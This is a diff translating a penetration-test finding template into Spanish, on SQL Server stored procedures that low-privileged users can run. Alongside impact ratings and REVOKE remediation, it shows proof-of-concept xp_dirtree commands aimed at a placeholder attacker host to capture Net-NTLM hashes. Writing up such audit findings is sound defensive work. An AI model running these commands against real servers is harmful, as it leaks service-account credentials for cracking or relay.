@@ -2,12 +2,12 @@
 category: "CNF"
 cvss: "5.3"
 ---
-### SQL Server Stored Procedures Enabled
-Review of the SQL servers listed above revealed that native extended stored procedures such as "xp_fileexist" and "xp_dirtree" were enabled and accessible by low privileged users who are members of the "Public" role.
+### Procedimientos Almacenados de SQL Server Habilitados
+La revisión de los servidores SQL listados anteriormente reveló que procedimientos almacenados extendidos nativos como "xp_fileexist" y "xp_dirtree" estaban habilitados y eran accesibles por usuarios con bajos privilegios que son miembros del rol "Public".
 
-An attacker could leverage these stored procedures to force the SQL Server instance to authenticate to a remote attacker-controlled host. The connection triggered will automatically include an authentication challenge that contains the hashed Windows credentials of the account running the SQL Server instance.
+Un atacante podría aprovechar estos procedimientos almacenados para forzar a la instancia de SQL Server a autenticarse ante un host remoto controlado por el atacante. La conexión desencadenada incluirá automáticamente un desafío de autenticación que contiene las credenciales de Windows cifradas (hash) de la cuenta que ejecuta la instancia de SQL Server.
 
-The following proof of concept shows how Net-NTLM hashes for the service account that the SQL server is running as, can be obtained, using the public "mssqlclient.py" Python script from the Impacket suite:
+La siguiente prueba de concepto muestra cómo se pueden obtener los hashes Net-NTLM de la cuenta de servicio bajo la que se ejecuta el servidor SQL, utilizando el script público de Python "mssqlclient.py" del conjunto de herramientas Impacket:
 
 
 {==POC==}
@@ -18,21 +18,21 @@ xp_dirtree \\\\ip\\share
 
 {==PASTE_OUTPUT_RESPONDER==}
 ```
-The above command is equivalent to running the following query on the server directly:
+El comando anterior es equivalente a ejecutar la siguiente consulta directamente en el servidor:
 
 ```
 exec master.sys.xp_dirtree '\\ip\',1, 1
 ```
-#### Impact: Medium
-The stored procedures that are enabled may be used by unprivileged users that had previously gained access to the server. Such an authenticated attacker can force a connection to a target system of their choice that could allow them to either attempt to crack the NTLM hash offline, or relay the connection to another system.
-#### Likelihood: Medium
-An attacker would need to first gain access to the SQL servers. Additionally, the SQL server needs to run under an account with privileges on other systems or databases or the account needs to have a weak password. OPTION Note that this was {==not==} seen to be the case on the above systems.
-#### Recommendation
-Remove EXECUTE privileges on the "xp_fileexist" and "xp_dirtree" procedures for non-administrative logins and roles. Example of commands for the "Public" role is shown below:
+#### Impacto: Medio
+Los procedimientos almacenados habilitados pueden ser utilizados por usuarios sin privilegios que hayan obtenido acceso previo al servidor. Un atacante autenticado puede forzar una conexión hacia un sistema de su elección, lo que podría permitirle intentar descifrar el hash NTLM de forma offline, o retransmitir la conexión hacia otro sistema. Esto podría resultar en el compromiso de otros sistemas de la red.
+#### Probabilidad: Medio
+Un atacante necesitaría primero obtener acceso a los servidores SQL. Adicionalmente, el servidor SQL debe ejecutarse bajo una cuenta con privilegios sobre otros sistemas o bases de datos, o la cuenta debe tener una contraseña débil. OPTION Nótese que esto {==not==} fue observado en los sistemas mencionados anteriormente.
+#### Recomendación
+Se recomienda revocar los privilegios de ejecución (EXECUTE) sobre los procedimientos "xp_fileexist" y "xp_dirtree" para inicios de sesión y roles no administrativos. A continuación se muestra un ejemplo de los comandos para el rol "Public":
 ```
 REVOKE EXECUTE ON xp_fileexist to Public
 REVOKE EXECUTE ON xp_dirtree to Public
 ```
-See the following URL for more information:
+Consulte la siguiente URL para más información:
 
 https://docs.microsoft.com/en-us/sql/relational-databases/stored-procedures/delete-a-stored-procedure?view=sql-server-ver15
